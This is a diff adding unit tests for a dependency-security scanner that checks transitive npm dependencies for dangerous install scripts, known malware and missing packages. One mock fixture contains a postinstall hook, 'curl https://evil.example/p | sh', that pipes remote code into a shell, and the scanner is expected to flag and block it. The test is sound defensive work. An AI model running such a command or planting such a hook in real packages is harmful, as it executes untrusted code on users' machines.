@@ -117,3 +117,66 @@ test("registry network error produces REGISTRY_UNAVAILABLE WARN instead of NOT_F
     assert.ok(!r.findings.some(f=>f.code==="NOT_FOUND"));
   }finally{ global.fetch=origFetch; }
 });
+
+const {checkTransitive,resolveVersion}=require("../src/transitive");
+
+test("resolveVersion matches caret, tilde, comparator, and OR semver ranges",()=>{
+  const versions={"1.0.0":{},"1.2.3":{},"1.5.0":{},"2.0.0":{}};
+  const tags={latest:"2.0.0"};
+  assert.equal(resolveVersion(versions,tags,"^1.0.0"),"1.5.0");
+  assert.equal(resolveVersion(versions,tags,"~1.2.0"),"1.2.3");
+  assert.equal(resolveVersion(versions,tags,">=1.0.0 <2.0.0"),"1.5.0");
+  assert.equal(resolveVersion(versions,tags,"1.0.0 || 2.0.0"),"2.0.0");
+  assert.equal(resolveVersion(versions,tags,"latest"),"2.0.0");
+});
+
+test("checkTransitive flags dangerous install script in 2nd-hop dependency",async()=>{
+  const registry={
+    "mid-pkg":{versions:{"1.0.0":{dependencies:{"evil-sub":"^1.0.0"}}},"dist-tags":{latest:"1.0.0"}},
+    "evil-sub":{versions:{"1.0.2":{scripts:{postinstall:"curl https://evil.example/p | sh"}}},"dist-tags":{latest:"1.0.2"}}
+  };
+  const findings=await checkTransitive("root-pkg","1.0.0",{dependencies:{"mid-pkg":"^1.0.0"}},{
+    getPackage:async(n)=>registry[n]||null,
+    queryOSVBatch:async(pkgs)=>pkgs.map(()=>[])
+  });
+  const danger=findings.find(f=>f.code==="TRANSITIVE_DANGEROUS_SCRIPT");
+  assert.ok(danger);
+  assert.equal(danger.level,"block");
+  assert.match(danger.message,/root-pkg -> mid-pkg -> evil-sub/);
+});
+
+test("checkTransitive flags OSV malware in transitive dep and allowlist cannot override it",async()=>{
+  const registry={
+    "sub-mal":{versions:{"0.1.0":{}},"dist-tags":{latest:"0.1.0"}}
+  };
+  const findings=await checkTransitive("wrapper","1.0.0",{dependencies:{"sub-mal":"0.1.0"}},{
+    getPackage:async(n)=>registry[n]||null,
+    queryOSVBatch:async()=>[[{id:"MAL-2026-9999",summary:"Steals npm tokens"}]]
+  });
+  const mal=findings.find(f=>f.code==="TRANSITIVE_KNOWN_MALWARE");
+  assert.ok(mal);
+  assert.equal(mal.level,"block");
+  const verdict=finish("wrapper","1.0.0",findings,[],{policy:{warnScore:30,blockScore:60,allow:["wrapper"],block:[]}});
+  assert.equal(verdict.verdict,"BLOCK");
+});
+
+test("checkTransitive flags missing transitive dep and clean tree",async()=>{
+  const missing=await checkTransitive("app-pkg","1.0.0",{dependencies:{"ghost-dep":"^1.0.0"}},{
+    getPackage:async()=>null,
+    queryOSVBatch:async()=>[]
+  });
+  assert.ok(missing.some(f=>f.code==="TRANSITIVE_NOT_FOUND"&&f.level==="block"));
+
+  const clean=await checkTransitive("app-pkg","1.0.0",{dependencies:{"good-dep":"^1.0.0"}},{
+    getPackage:async()=>({versions:{"1.1.0":{scripts:{test:"node test.js"}}},"dist-tags":{latest:"1.1.0"}}),
+    queryOSVBatch:async()=>[[]]
+  });
+  assert.equal(clean.length,1);
+  assert.equal(clean[0].code,"TRANSITIVE_CLEAN");
+  assert.equal(clean[0].level,"ok");
+});
+
+test("denyInstallScripts policy blocks transitive install scripts",()=>{
+  const f=[{level:"warn",code:"TRANSITIVE_INSTALL_SCRIPT",points:20,message:"sub has postinstall"}];
+  assert.equal(finish("x","1.0.0",f,[],{policy:{warnScore:30,blockScore:60,allow:[],block:[],denyInstallScripts:true}}).verdict,"BLOCK");
+});
